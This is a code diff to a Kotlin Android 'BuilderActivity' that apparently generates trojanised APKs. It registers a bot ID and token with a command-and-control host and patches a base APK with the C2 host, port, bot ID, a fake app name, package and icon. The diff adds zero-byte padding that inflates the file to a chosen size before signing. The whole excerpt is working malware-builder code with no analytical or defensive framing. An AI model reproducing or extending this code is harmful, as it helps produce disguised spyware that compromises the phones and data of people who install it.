@@ -382,7 +382,6 @@ class BuilderActivity : Activity() {
                     register(C2_HOST, C2_PORT, genId, genTok, "pwd")
 
                     // ── Icon — exact API from IconForge.kt ─────────────────
-                    // renderSet(ctx: Context, src: File): Map<String, ByteArray>
                     val iconSet: Map<String, ByteArray> = iconFile?.let {
                         try { IconForge.renderSet(this, it) }
                         catch (_: Throwable) { emptyMap() }
@@ -393,8 +392,6 @@ class BuilderActivity : Activity() {
                     log("      ${base.size / 1024} KB")
 
                     // ── PatchSpec — exact fields from ApkPatcher.kt ────────
-                    // data class PatchSpec(c2Host, c2Port, botId, genId, tokenHash,
-                    //                      appLabel, pkgName, scheme, iconSet)
                     val spec = PatchSpec(
                         c2Host          = C2_HOST,
                         c2Port          = C2_PORT,
@@ -404,12 +401,10 @@ class BuilderActivity : Activity() {
                         appLabel        = name,
                         pkgName         = pkg,
                         scheme          = "ws",
-                        iconSet         = iconSet,
-                        targetSizeBytes = sizeMb * 1024L * 1024L
+                        iconSet         = iconSet
                     )
 
                     log("[2/4] Patching…")
-                    // patch(baseApk: ByteArray, spec: PatchSpec, workDir: File): ByteArray
                     val patched = ApkPatcher.patch(base, spec, cacheDir)
                     log("      ${patched.size / 1024} KB")
 
@@ -417,8 +412,22 @@ class BuilderActivity : Activity() {
                     val unsigned = File(cacheDir, "unsigned_${System.currentTimeMillis()}.apk")
                     FileOutputStream(unsigned).use { it.write(patched) }
 
+                    // ✅ FIX: Pad the APK with zeros BEFORE signing
+                    if (sizeMb > 0) {
+                        val targetBytes = sizeMb * 1024L * 1024L
+                        val paddingNeeded = targetBytes - unsigned.length()
+                        
+                        if (paddingNeeded > 0) {
+                            log("      Padding: +${paddingNeeded / 1024 / 1024} MB")
+                            // Zip files ignore trailing data, so this is safe
+                            FileOutputStream(unsigned, true).use { out ->
+                                // Cast to Int is safe because max UI size is 499MB
+                                out.write(ByteArray(paddingNeeded.toInt()))
+                            }
+                        }
+                    }
+
                     log("[3/4] Signing…")
-                    // sign(ctx: Context, unsigned: File, out: File): Boolean
                     val signed = File(cacheDir, "signed_${System.currentTimeMillis()}.apk")
                     val ok = try { Signer.sign(this, unsigned, signed) } catch (_: Throwable) { false }
 
